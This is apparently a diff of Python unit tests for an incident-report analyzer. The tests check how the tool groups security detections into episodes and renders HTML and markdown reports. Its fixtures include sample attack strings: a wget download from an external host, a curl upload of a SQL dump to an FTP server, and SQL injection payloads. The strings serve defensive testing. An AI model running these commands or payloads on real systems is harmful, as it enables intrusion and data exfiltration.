@@ -73,6 +73,18 @@ class IncidentReportTest(unittest.TestCase):
     def both(self):
         return (("html", self.html), ("md", self.md))
 
+    def part(self, name, head):
+        """The text of the level-2 section head, to the next one (tag-stripped for html)."""
+        if name == "md":
+            i = self.md.index(f"## {head}\n")
+            j = self.md.find("\n## ", i + 3)
+            return self.md[i:j if j >= 0 else len(self.md)]
+        i = self.html_raw.index(f"<h2>{head}</h2>")
+        j = self.html_raw.find("<h2>", i + 4)
+        part = re.sub(r"<(?:/?(?:li|p|h\d|tr|div|ol|ul|section|details|summary|table)\b[^>]*|br\s*/?)>", "\n",
+                      self.html_raw[i:j if j >= 0 else None])          # a line per block, as in the markdown
+        return re.sub(r"[ \t]+", " ", html.unescape(re.sub(r"<[^>]+>", " ", part)))
+
     def test_discovered_with_its_outputs(self):
         self.assertEqual(self.an.title, "Incident report")
         self.assertEqual(set(self.an.outputs), {"incident_report.html", "incident_report.md", "incident_events.xlsx",
@@ -80,26 +92,33 @@ class IncidentReportTest(unittest.TestCase):
         self.assertTrue(isinstance(self.summary, dict))
 
     def test_layers_from_the_forest_to_the_trees(self):
-        for name, text in self.both():
+        # spec R7: the scenario, the timeline and its table, the episode cards, then their evidence and references
+        heads = ("What happened", "Timeline and episodes", "Episodes", "Credentials found", "Indicators",
+                 "Recommended actions", "Scope and limits")
+        for name, mark in (("md", "\n## {}\n"), ("html", "<h2>{}</h2>")):
+            text = self.md if name == "md" else self.html_raw
             with self.subTest(name):
-                pos = [text.find(h) for h in ("Summary", "Timeline", "Steps", "Anomalous activity", "Indicators",
-                                              "Recommended actions", "Scope and limits")]
-                self.assertTrue(all(p >= 0 for p in pos), pos)
+                pos = [text.find(mark.format(h)) for h in heads]
+                self.assertTrue(all(p >= 0 for p in pos), list(zip(heads, pos)))
                 self.assertEqual(pos, sorted(pos))
 
     def summary_of(self, text):
-        return text[text.find("Summary"):text.find("Timeline")]
+        return self.part("md" if text is self.md else "html", "What happened")
 
     def test_summary_names_the_entry_point(self):
         for name, text in self.both():
             with self.subTest(name):
-                # Z (owner, 2026-12-11): how it started is the scenario's first item, told in words: the key
-                # address's spike on the web server, which the later steps on web-01 share an entity with
-                line = next(x for x in self.summary_of(text).splitlines() if "How it started" in x)
-                self.assertIn("2026-10-21 06:00", line)
-                self.assertIn("spike", line)
+                # Z (owner, 2026-12-11): how it started is the scenario's first episode, told in words. The key
+                # address's 06:00 spike on the web server holds web-01 only as a value steady in its source (not a
+                # driver, nothing first seen): it links nothing, so the scenario opens with the SQL injection
+                line = next(x for x in self.summary_of(text).splitlines() if "How it started" in x or
+                            "the scenario begins" in x)
+                self.assertIn("2026-10-21 17:05", line)
+                self.assertIn("SQL injection", line)
                 self.assertIn("web-01", line)
-                self.assertIn("item 1 of What happened", line)
+                self.assertIn("begins with E3", line)
+                self.assertIn("the probable entry point", line)
+                self.assertNotIn("06:00", line)
 
     def test_summary_answers_what_ran_leaked_and_left(self):
         # owner, 2026-12-10: tell how it was compromised, whether credentials leaked or only remote commands ran,
@@ -115,7 +134,7 @@ class IncidentReportTest(unittest.TestCase):
                 self.assertIn("db_password", line("Credentials in clear"))
                 self.assertIn("private key", line("Credentials in clear"))
                 self.assertIn("after the first command", line("Credentials in clear"))
-                self.assertIn("ET WEB_SERVER SQL Injection Attempt: 1 alert (step 1).", line("IDS alerts"))
+                self.assertIn("ET WEB_SERVER SQL Injection Attempt: 1 alert (E2).", line("IDS alerts"))
                 self.assertNotIn("Not seen", self.summary_of(text))
 
     def test_summary_shows_the_command_and_whether_it_ran(self):
@@ -123,17 +142,17 @@ class IncidentReportTest(unittest.TestCase):
         # injected in a request is an attempt, not one shown to have run
         for name, text in self.both():
             with self.subTest(name):
-                cmd = next(x for x in self.summary_of(text).splitlines() if "Commands" in x)
+                cmd = next(x for x in self.summary_of(text).splitlines() if "Commands" in x and "parameter" in x)
                 self.assertIn("1 event was sent in a request, not shown to have run", cmd)
-                self.assertIn(html.escape(f"wget http://{EXT}/x.sh") if name == "html" else f"wget http://{EXT}/x.sh",
-                              cmd)
+                self.assertIn(f"wget http://{EXT}/x.sh", cmd)
                 self.assertIn("in parameter q of /cgi-bin/x.cgi", cmd)   # where it sat: run, or only carried
 
     def test_credentials_are_named_with_the_host_they_appeared_on(self):
         # kinds and hosts listed apart paired db_password with db-01, where only the key appeared
         for name, text in self.both():
             with self.subTest(name):
-                cred = next(x for x in self.summary_of(text).splitlines() if "Credentials in clear" in x)
+                cred = next(x for x in self.summary_of(text).splitlines() if "Credentials in clear" in x
+                            and "db_password" in x)
                 self.assertIn("db_password on web-01", cred)
                 self.assertIn("private key on db-01", cred)
 
@@ -141,7 +160,7 @@ class IncidentReportTest(unittest.TestCase):
         # the rule's title said a tool may have run, not what was taken or where it went
         for name, text in self.both():
             with self.subTest(name):
-                out = next(x for x in self.summary_of(text).splitlines() if "Data taken out" in x)
+                out = next(x for x in self.summary_of(text).splitlines() if "Data taken out" in x and "curl" in x)
                 self.assertIn(f"curl -T /tmp/a.sql ftp://{EXT}/", out)
                 self.assertNotIn("50.0 MB", out)       # 14.4: a byte spike is a change, not data taken out
                 self.assertNotIn("Dump, archive or upload tool", out)
@@ -150,39 +169,41 @@ class IncidentReportTest(unittest.TestCase):
     def test_sources_read_include_the_sources_of_every_step(self):
         for name, text in self.both():
             with self.subTest(name):
-                read = next(x for x in text[text.find("Scope and limits"):].splitlines() if "Sources read" in x)
+                read = next(x for x in self.part(name, "Scope and limits").splitlines() if "Sources read" in x
+                            and "·" in x)
                 self.assertIn("os · shell", read)
 
     def test_a_single_moment_is_one_time_not_a_range(self):
         for name, text in self.both():
             with self.subTest(name):
-                cmd = next(x for x in self.summary_of(text).splitlines() if "Commands" in x)
+                cmd = next(x for x in self.summary_of(text).splitlines() if "Commands" in x and "parameter" in x)
                 self.assertIn("at 2026-10-21 17:20:00 UTC", cmd)
                 self.assertNotIn("to 2026-10-21 17:20:00 UTC", cmd)
-                self.assertIn("when: 2026-10-21 17:00:00 UTC; 1 event", text)
+                self.assertIn("when: 2026-10-21 17:20:00 UTC; 1 event;", self.part(name, "Episodes"))
 
-    def test_spikes_and_new_sources_are_context_not_steps(self):
+    def test_spikes_and_new_sources_are_changes_not_detections(self):
+        # spec R6: one episode model; a spike or a new source is an episode of kind change, a matched rule one of
+        # kind detection
+        table = self.part("md", "Timeline and episodes")
+        rows = {r.split(" | ")[0].strip("| "): r for r in table.splitlines() if r.startswith("| E")}
+        self.assertIn("| a spike of the events of 203.0.113.7 in this source | change |", rows["E1"])
+        self.assertIn("| first events of 203.0.113.7 in this source, with a spike (+1 detection) | change |",
+                      rows["E2"])
+        self.assertIn("| Command injection | detection |", rows["E4"])
         for name, text in self.both():
             with self.subTest(name):
-                steps = text[text.find("## Steps") if name == "md" else text.find("Steps"):
-                             text.find("Anomalous activity")]
-                self.assertNotIn("Event spike", steps)
-                self.assertNotIn("New source", steps)
-                ctx = text[text.find("Anomalous activity"):text.find("Indicators")]
-                self.assertIn("Event spike", ctx)
-                self.assertIn("New source", ctx)
-                change = next(x for x in self.summary_of(text).splitlines() if "Changes in the period" in x)
-                self.assertIn("C1", change)
-                self.assertIn("C2", change)
+                cards = self.part(name, "Episodes")
+                self.assertIn("E1: Event spike in web · access", cards)
+                self.assertIn("E2: New source with a spike in ids · suricata", cards)
 
     def test_context_detail_does_not_repeat_the_when_column(self):
         # field digest v8: "+X | ... | first event <time>, N h after the period starts; ..."
         for name, text in self.both():
             with self.subTest(name):
-                ctx = text[text.find("Anomalous activity"):text.find("Indicators")]
-                self.assertIn("busiest hour of its first day", ctx)
-                self.assertNotIn("first event 20", ctx)
-                self.assertNotIn("after the period starts", ctx)
+                cards = self.part(name, "Episodes")
+                self.assertIn("busiest hour of its first day", cards)
+                self.assertNotIn("first event 20", cards)
+                self.assertNotIn("after the period starts", cards)
 
     def test_volume_in_bytes_not_events(self):
         for name, text in self.both():
@@ -193,24 +214,26 @@ class IncidentReportTest(unittest.TestCase):
     def test_phases_in_kill_chain_order(self):
         for name, text in self.both():
             with self.subTest(name):
-                chain = text[text.find("Timeline"):text.find("Steps")]
+                acts = self.part(name, "Recommended actions")
                 order = ["Initial access", "Execution", "Credential access", "Collection and exfiltration"]
-                pos = [chain.find(p) for p in order]
+                pos = [acts.find(p) for p in order]
                 self.assertTrue(all(p >= 0 for p in pos), list(zip(order, pos)))
                 self.assertEqual(pos, sorted(pos))
 
     def test_links_state_their_evidence(self):
+        # an episode follows another through the most specific entity they share, named once; time alone links
+        # nothing
         for name, text in self.both():
             with self.subTest(name):
-                steps = text[text.find("Steps"):text.find("Context")]
-                # the command injection and the upload both hold EXT: the only "most likely" link
-                self.assertEqual(len(re.findall(r"most likely led to", steps)), 1, steps)
-                line = next(x for x in steps.splitlines() if "most likely led to" in x)
-                self.assertIn(EXT, line)
-                self.assertIn("Command injection", line)
-                # the SQL injection and the command injection share only the host
-                self.assertIn("on the same host web-01", steps)
-                self.assertIn("followed", steps)
+                story = self.summary_of(text)
+                upload = next(x for x in story.splitlines() if "E6 · " in x)
+                self.assertIn(f"follows E4, shown via {EXT}", upload)
+                self.assertNotIn(f"ftp://{EXT}/", upload)                # one entity, the most specific
+                cred = next(x for x in story.splitlines() if "E5 · " in x)
+                self.assertIn("follows E4, shown via web-01", cred)
+                cards = self.part(name, "Episodes")
+                self.assertIn(f"follows E4 (Command injection), 40 min later, shown via {EXT}", cards)
+                self.assertNotIn("most likely led to", text)
 
     def test_every_payload_decoded_and_none_capped(self):
         for name, text in self.both():
@@ -241,17 +264,17 @@ class IncidentReportTest(unittest.TestCase):
     def test_indicators_listed_without_the_investigated_value(self):
         for name, text in self.both():
             with self.subTest(name):
-                ind = text[text.find("Indicators"):text.find("Recommended actions")]
+                ind = self.part(name, "Indicators")
                 self.assertIn(EXT, ind)
                 self.assertIn("db-01", ind)
                 self.assertNotIn("203.0.113.7", ind)
-                if name == "md":                              # grouped by the steps that hold them
-                    self.assertIn("| 3, 5 | ip |", ind)
+                if name == "md":                              # grouped by the episodes that hold them
+                    self.assertIn("| E4, E6 | ip |", ind)
 
     def test_scope_states_criteria_and_inference(self):
         for name, text in self.both():
             with self.subTest(name):
-                scope = text[text.find("Scope and limits"):]
+                scope = self.part(name, "Scope and limits")
                 self.assertIn("web · access", scope)
                 self.assertIn("UNION SELECT", scope)          # the SQL injection rule's criterion
                 self.assertIn("inferred", scope)
@@ -260,33 +283,34 @@ class IncidentReportTest(unittest.TestCase):
         # owner, 2026-12-10: the steps showed every related event in full, not the relevant part
         for name, text in self.both():
             with self.subTest(name):
-                steps = text[text.find("Steps"):text.find("Indicators")]
-                self.assertIn(f"curl -T /tmp/a.sql ftp://{EXT}/", steps)
-                self.assertNotIn("NOISEMARK", steps)
-                self.assertNotIn("Events (", steps)
+                cards = self.part(name, "Episodes")
+                self.assertIn(f"curl -T /tmp/a.sql ftp://{EXT}/", cards)
+                self.assertNotIn("NOISEMARK", cards)
+                self.assertNotIn("Events (", cards)
 
     def test_payloads_isolated_and_grouped_by_pattern(self):
         # owner, 2026-12-10: isolate the payloads first, not the raw event, so the pattern shows without reading
         for name, text in self.both():
             with self.subTest(name):
-                steps = text[text.find("Steps"):text.find("Indicators")]
-                self.assertNotIn("HTTP/1.1", steps)                     # the parameter's value, not the request
-                self.assertRegex(steps, r"25x\W+N' AND SLEEP\(N\)--")   # 25 payloads, one pattern
-                self.assertRegex(steps, r"in parameter id of /p,")
-                self.assertIn("1' UNION SELECT password FROM users--", steps)
+                cards = self.part(name, "Episodes")
+                sqli = cards[cards.find("E3: SQL injection"):cards.find("E4: Command injection")]
+                self.assertNotIn("HTTP/1.1", sqli)                      # the parameter's value, not the request
+                self.assertRegex(sqli, r"25x\W+N' AND SLEEP\(N\)--")    # 25 payloads, one pattern
+                self.assertRegex(sqli, r"in parameter id of /p,")
+                self.assertIn("1' UNION SELECT password FROM users--", sqli)
 
     def test_a_patterns_payloads_are_folded_in_the_markdown(self):
         # less is better: the pattern line already says 25 distinct payloads; each stays one click away
-        steps = self.md[self.md.find("## Steps"):self.md.find("## Context")]
-        fold = steps[steps.find("<details>"):steps.find("</details>")]
+        cards = self.part("md", "Episodes")
+        fold = cards[cards.find("<details>"):cards.find("</details>")]
         self.assertIn("<summary>The 25 payloads</summary>", fold)
         for i in range(25):
             self.assertIn(f"{i}' AND SLEEP(5)--", fold)
 
     def test_a_fold_does_not_repeat_what_its_payloads_share(self):
         # less is better: 25 lines of "1x, first <same time>" repeat what the pattern line already says
-        steps = self.md[self.md.find("## Steps"):self.md.find("## Context")]
-        fold = steps[steps.find("<details>"):steps.find("</details>")]
+        cards = self.part("md", "Episodes")
+        fold = cards[cards.find("<details>"):cards.find("</details>")]
         self.assertNotIn("x, first", fold)
         self.assertIn("- `7' AND SLEEP(5)--`", fold)
         hfold = self.html_raw[self.html_raw.find("The 25 payloads"):]
@@ -295,27 +319,34 @@ class IncidentReportTest(unittest.TestCase):
         self.assertIn("7&#x27; AND SLEEP(5)--", hfold.replace("&#39;", "&#x27;"))
 
     def test_scope_lines_end_with_a_period(self):
-        scope = self.md[self.md.find("## Scope and limits"):]
-        self.assertRegex(scope, r"- Sources read: [^\n]*\.\n")
+        scope = self.part("md", "Scope and limits")
+        self.assertRegex(scope, r"- \*\*Sources read\*\*: [^\n]*\.\n")
         for line in scope.splitlines()[1:]:          # the criteria too
             if line.startswith("- "):
                 self.assertTrue(line.endswith("."), line)
 
-    def test_context_action_names_the_context_table(self):
-        acts = self.md[self.md.find("## Recommended actions"):self.md.find("## Scope")]
+    def test_the_changes_action_names_its_episodes(self):
+        acts = self.part("md", "Recommended actions")
         self.assertNotIn("Spread", acts)
-        self.assertIn("- New sources and spikes: ", acts)
+        self.assertIn("- **New sources and spikes (E1, E2, E8)**: ", acts)
 
     def test_whole_events_in_a_folded_appendix(self):
         tail = self.html[self.html.find("Scope and limits"):]
-        self.assertIn("Events behind each step", tail)
+        self.assertIn("Events behind each episode", tail)
         self.assertIn("NOISEMARKA", tail)
         self.assertIn("NOISEMARKB", tail)
         self.assertRegex(self.html_raw, r'<section class="events">')
-        self.assertIn(".events{display:none}", self.html_raw)          # a printed or shared PDF leaves them out
+        print_css = re.search(r"@media print\{[^@]*", self.html_raw).group(0)   # a printed or shared PDF leaves them out
+        self.assertIn(".events,", print_css)
+        self.assertNotIn("Events behind each", self.md)
 
-    def test_html_needs_no_script(self):
-        self.assertNotIn("<script", self.html_raw.lower())
+    def test_the_only_script_draws_the_timeline(self):
+        # spec R7: the timeline's filters and zoom are the report's one script, written without markup sinks
+        from voyager.analyzers.incident import timechart
+        scripts = re.findall(r"<script>(.*?)</script>", self.html_raw, re.S)
+        self.assertEqual(scripts, [timechart.SCRIPT])
+        for sink in ("inner" + "HTML", "outer" + "HTML", "insertAdjacent" + "HTML", "document." + "write"):
+            self.assertNotIn(sink, scripts[0])
         self.assertIn("<details", self.html_raw)
 
 
@@ -418,15 +449,6 @@ class SummaryPartsTest(unittest.TestCase):
     def step(self, n, title, patterns=()):
         return {"n": n, "f": {"title": title, "t0": 0}, "patterns": [{"items": [(p, 1, 0) for p in patterns]}]}
 
-    def test_a_link_names_its_most_specific_indicator_and_counts_the_rest(self):
-        from voyager.analyzers import incident
-        s = self.step(2, "Command injection")
-        s["link"] = {"kind": "indicator", "step": self.step(1, "SQL injection"), "gap": 600,
-                     "shared": ["203.0.113.9", "198.51.100.1", "example.org"]}
-        text = incident.link_sentence(s)
-        self.assertIn("both hold 203.0.113.9 and 2 other shared indicators (listed under indicators).", text)
-        self.assertNotIn("198.51.100.1", text)
-
     def test_commands_are_told_apart_by_how_they_were_seen(self):
         # owner: tell whether commands ran or the account was only used for remote calls; field digest v9 mixed
         # processes a host ran with commands sent in request bodies under one "Commands run"
@@ -453,10 +475,10 @@ class SummaryPartsTest(unittest.TestCase):
                     "f": {"title": title, "rule": rule, "t0": 100.0 + n, "t1": None, "source": "os · shell"}}
         steps = [st(1, "web.cmd", "Command injection", "execution"),
                  st(2, "ids.alert", "IDS alert", "execution", {"Exec in HTTP POST": 3})]
-        lines = dict(incident.summary({}, {"steps": steps, "context": [], "entry": None, "sign": None}))
-        self.assertIn("(step 1)", lines["Commands"])
+        lines = dict(incident.summary({}, {"steps": steps, "context": [], "entry": None, "sign": None, "episodes": {"start": None, "all": [], "chain": [], "threads": []}}))
+        self.assertIn("(1)", lines["Commands"])
         self.assertNotIn("IDS alert", lines["Commands"])
-        self.assertIn("Exec in HTTP POST: 3 alerts (step 2).", lines["IDS alerts"])
+        self.assertIn("Exec in HTTP POST: 3 alerts (2).", lines["IDS alerts"])
 
     def test_credential_kinds_are_named_from_the_masked_evidence(self):
         from voyager.analyzers import incident
@@ -513,7 +535,7 @@ class SummaryPartsTest(unittest.TestCase):
                  st(2, "os · shell", 200.0, "run as a process", "curl -u CORP\\asmith:**** x", "app-01"),
                  st(3, "web · waf", 300.0, "outside the URL of POST /api", "curl -u CORP\\asmith:**** y", "web-01"),
                  st(4, "web · proxy", 400.0, "in parameter key of /x", "api_key=****", "web-02")]
-        line = dict(incident.summary({}, {"steps": steps, "context": [], "entry": None, "sign": None}))[
+        line = dict(incident.summary({}, {"steps": steps, "context": [], "entry": None, "sign": None, "episodes": {"start": None, "all": [], "chain": [], "threads": []}}))[
             "Credentials in clear"]
         parts = line.split("; ")
         self.assertTrue(parts[0].startswith("in log records of app · json, written into those logs (anyone who can "
@@ -544,9 +566,9 @@ class SummaryPartsTest(unittest.TestCase):
              "where": "run as a process"}
         s = {"n": 1, "phase": "execution", "hosts": ["app-01"], "sigs": {}, "patterns": [g],
              "f": {"title": "Command injection", "rule": "web.cmd", "t0": 100.0, "t1": None, "source": "os · shell"}}
-        lines = dict(incident.summary({}, {"steps": [s], "context": [], "entry": None, "sign": None}))
+        lines = dict(incident.summary({}, {"steps": [s], "context": [], "entry": None, "sign": None, "episodes": {"start": None, "all": [], "chain": [], "threads": []}}))
         self.assertIn("password of CORP\\jdoe on app-01", lines["Credentials in clear"])
-        self.assertIn("(step 1)", lines["Commands"])
+        self.assertIn("(1)", lines["Commands"])
         self.assertNotIn("credentials", lines.get("Not seen", ""))
         self.assertNotIn("after the first command", lines["Credentials in clear"])   # given to it, not after it
 
@@ -570,10 +592,13 @@ class IndicatorGroupsTest(unittest.TestCase):
     def test_values_held_by_the_same_steps_share_one_row(self):
         # field digest: 665 indicator rows, 261 of them held by the same two steps
         from voyager.analyzers import incident
-        inds = {("ip", "203.0.113.9"): {"ts": [5], "steps": [1, 2]}, ("ip", "198.51.100.1"): {"ts": [2], "steps": [1, 2]},
-                ("url", "http://example.org/a"): {"ts": [3], "steps": [2]}}
+        e1, e2 = {"n": "E1"}, {"n": "E2"}
+        inds = {("ip", "203.0.113.9"): {"ts": [5], "steps": [e1, e2]},
+                ("ip", "198.51.100.1"): {"ts": [2], "steps": [e1, e2]},
+                ("url", "http://example.org/a"): {"ts": [3], "steps": [e2]}}
         self.assertEqual(incident.indicator_groups(inds),
-                         [((1, 2), "ip", 2, 5, ["198.51.100.1", "203.0.113.9"]), ((2,), "url", 3, 3, ["http://example.org/a"])])
+                         [(("E1", "E2"), "ip", 2, 5, ["198.51.100.1", "203.0.113.9"]),
+                          (("E2",), "url", 3, 3, ["http://example.org/a"])])
 
 
 class ShellCommandTest(unittest.TestCase):
@@ -606,13 +631,15 @@ class ShellCommandTest(unittest.TestCase):
                              "t0": 100 * i, "t1": None, "count": 1, "sev": "high", "criterion": "a shell chained",
                              "detail": "", "hits": [i - 1]} for i in (1, 2)]}
         crit = [(k, v) for k, v in incident.scope(res, incident.build(res, set())) if k.startswith("Criterion")]
-        self.assertEqual(crit, [("Criterion: Command injection, Shell command", "a shell chained.")])
+        self.assertIn(("Criterion: Command injection, Shell command", "a shell chained."), crit)
+        self.assertEqual([k for k, _ in crit if "Shell command" in k or "Command injection" in k],
+                         ["Criterion: Command injection, Shell command"])
 
 
 class SameEventsTest(unittest.TestCase):
-    def test_steps_matching_the_same_events_say_so(self):
+    def test_detections_matching_the_same_events_are_one_episode(self):
         # field digest: an IDS alert, a command and a credential were the same requests, told as one step leading to
-        # the next "0 s later" with a list of shared addresses
+        # the next "0 s later" with a list of shared addresses; spec R6: they are one episode
         from voyager.analyzers import incident
         raw = f'POST /v1/x HTTP/1.1 {{"q":"a; wget http://{EXT}/x.sh","password":"hunter22"}}'
         other = f'GET /y?z=1 HTTP/1.1 from {EXT}'
@@ -623,10 +650,12 @@ class SameEventsTest(unittest.TestCase):
         res = {"hits": [{"t": 100, "host": "web-01", "raw": raw}, {"t": 200, "host": "web-01", "raw": raw},
                         {"t": 150, "host": "web-01", "raw": other}],
                "findings": [f(1, "web.cmd", "Command injection", [0, 1]), f(2, "leak.secret", "Credential in clear", [1, 2])]}
+        from voyager.analyzers.incident import episodes
         model = incident.build(res, set())
-        text = incident.link_sentence(model["steps"][1])
-        self.assertIn("1 of these events also matched step 1 (Command injection)", text)
-        self.assertNotIn("most likely led to", text)
+        eps = incident.episodes_of(res, model)["all"]
+        self.assertEqual(len(eps), 1, [e["what"] for e in eps])
+        self.assertEqual([s["f"]["title"] for s in episodes.steps_of(eps[0])],
+                         ["Command injection", "Credential in clear"])
 
 
 class NoLinkTest(unittest.TestCase):
@@ -642,8 +671,8 @@ class NoLinkTest(unittest.TestCase):
         an = analyzers.discover(None)["incident"]
         an.analyze(an.events(ed), out, {"entities_dir": str(ed)})
         md = (out / "incident_report.md").read_text(encoding="utf-8")
-        sit = md[md.find("Summary"):md.find("Timeline")].replace("**", "")
-        self.assertIn("item 1 of What happened", sit)                    # Z: the scenario's first item
+        sit = md[md.find("## What happened"):md.find("## Timeline")].replace("**", "")
+        self.assertIn("How it started: ", sit)                           # Z: the scenario's first episode
         self.assertNotIn("most likely led to", md)
         # generic: an investigation without commands or credentials says so in one line, no empty answers
         self.assertIn("Not seen: commands, credentials in clear, data taken out.", sit)
@@ -670,7 +699,7 @@ class NoLinkTest(unittest.TestCase):
         start = dict(incident.summary(res, model))["How it started"]
         self.assertIn("Command injection", start)
         self.assertNotIn("Path traversal", start)
-        crit = dict(incident.scope(res, model))["Criterion: How it started"]
+        crit = dict(incident.scope(res, model))["Criterion: Not linked and baseline"]
         self.assertIn("at least half the period", crit)
 
     def test_each_action_names_its_steps_and_hosts(self):
@@ -685,29 +714,18 @@ class NoLinkTest(unittest.TestCase):
                         {"t": 200, "host": "app-01", "raw": f"GET /x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1"}],
                "findings": [step(0, "leak.secret", "Credential in clear", "web-01", 100),
                             step(1, "web.cmd", "Command injection", "app-01", 200)]}
-        acts = incident.actions(incident.build(res, set()))
-        self.assertIn(("Credential access (step 1 on web-01)",), [(k,) for k, _ in acts])
-        self.assertIn(("Execution (step 2 on app-01)",), [(k,) for k, _ in acts])
+        model = incident.build(res, set())
+        incident.episodes_of(res, model)
+        acts = incident.actions(model)
+        self.assertIn(("Credential access (E1 on web-01)",), [(k,) for k, _ in acts])
+        self.assertIn(("Execution (E2 on app-01)",), [(k,) for k, _ in acts])
 
-    def test_changes_of_several_kinds_are_counted_by_kind(self):
-        from voyager.analyzers import incident
-        H = 3600
-
-        def ctx(src, rule, title, h):
-            return {"id": src + rule, "rule": rule, "title": title, "source": src, "t0": h * H, "t1": 599 * H,
-                    "count": 7, "sev": "medium", "criterion": "", "detail": ""}
-        res = {"period": [0, 600 * H - 1], "hits": [],
-               "findings": [ctx("vault", "timeline.new", "New source", 245),
-                            ctx("syslog", "timeline.back", "Back after a silence", 246),
-                            ctx("audit", "timeline.busy", "Busy window", 400)]}
-        line = dict(incident.summary(res, incident.build(res, set())))["Changes in the period"]
-        self.assertIn("3 changes in 2 bursts (1 source appeared, 1 came back after a silence, 1 had a busy window)",
-                      line)
-
-    def test_changes_are_told_as_bursts_holding_the_steps(self):
+    def test_changes_are_episodes_holding_the_detections_inside_them(self):
         # owner, shapes #1, 2026-12-10: the activity centres on when new logs appeared and a window that stayed very
-        # active; "16 sources started or spiked; they are not attack patterns" hid that steps 1-8 came from them
+        # active; "16 sources started or spiked; they are not attack patterns" hid that steps 1-8 came from them.
+        # Spec R6: each change is an episode; a detection inside its window in its source is part of it
         from voyager.analyzers import incident
+        from voyager.analyzers.incident import episodes
         H = 3600
 
         def new(src, h, active=1):
@@ -724,24 +742,22 @@ class NoLinkTest(unittest.TestCase):
                             new("audit", 360), new("logs", 369, active=161), new("late", 532, active=68),
                             step(0, "leak.secret", "Credential in clear", "vault", 245),
                             step(1, "web.cmd", "Command injection", "logs", 369)]}
-        line = dict(incident.summary(res, incident.build(res, set())))["Changes in the period"]
-        self.assertIn("7 sources appeared in 4 bursts", line)
-        self.assertIn(f"{incident.when(245 * H)} (C1, where step 1 was seen)", line)
-        self.assertIn(f"{incident.when(263 * H)} (C2, C3, C4)", line)
-        self.assertIn(f"{incident.when(360 * H)} to {incident.when(369 * H)} (C5, C6, where step 2 was seen)", line)
-        self.assertIn("busy from then on: C6 (events in 161 of the 231 hours after it appeared)", line)
-        self.assertIn("C7 (events every hour since it appeared)", line)
-        self.assertNotIn("not attack patterns", line)
-        crit = dict(incident.scope(res, incident.build(res, set())))["Criterion: Changes in the period"]
-        self.assertIn("less than 12 hours apart", crit)
-        self.assertIn("at least half", crit)
+        model = incident.build(res, set())
+        eps = incident.episodes_of(res, model)["all"]
+        self.assertEqual([e["kind"] for e in eps], ["change"] * 7)
+        held = {e["source"]: [s["f"]["title"] for s in episodes.steps_of(e) if s["f"]["rule"] in ("leak.secret",
+                                                                                                    "web.cmd")]
+                for e in eps}
+        self.assertEqual(held["vault"], ["Credential in clear"])
+        self.assertEqual(held["logs"], ["Command injection"])
+        self.assertEqual(held["syslog"], [])
 
     def test_context_only_action_does_not_point_at_steps(self):
         # generic: an investigation with spikes but no attack steps has no "steps above" to blame
         from voyager.analyzers.incident import actions
-        acts = dict(actions({"steps": [], "phases": [], "context": [{"n": "C1"}]}))
-        self.assertEqual(list(acts), ["New sources and spikes"])
-        self.assertNotIn("steps above", acts["New sources and spikes"])
+        acts = dict(actions({"steps": [], "phases": [], "context": [{"n": "E1"}]}))
+        self.assertEqual(list(acts), ["New sources and spikes (E1)"])
+        self.assertNotIn("above", acts["New sources and spikes (E1)"])
 
     def test_empty_store_still_writes_a_report(self):
         tmp = tempfile.mkdtemp()
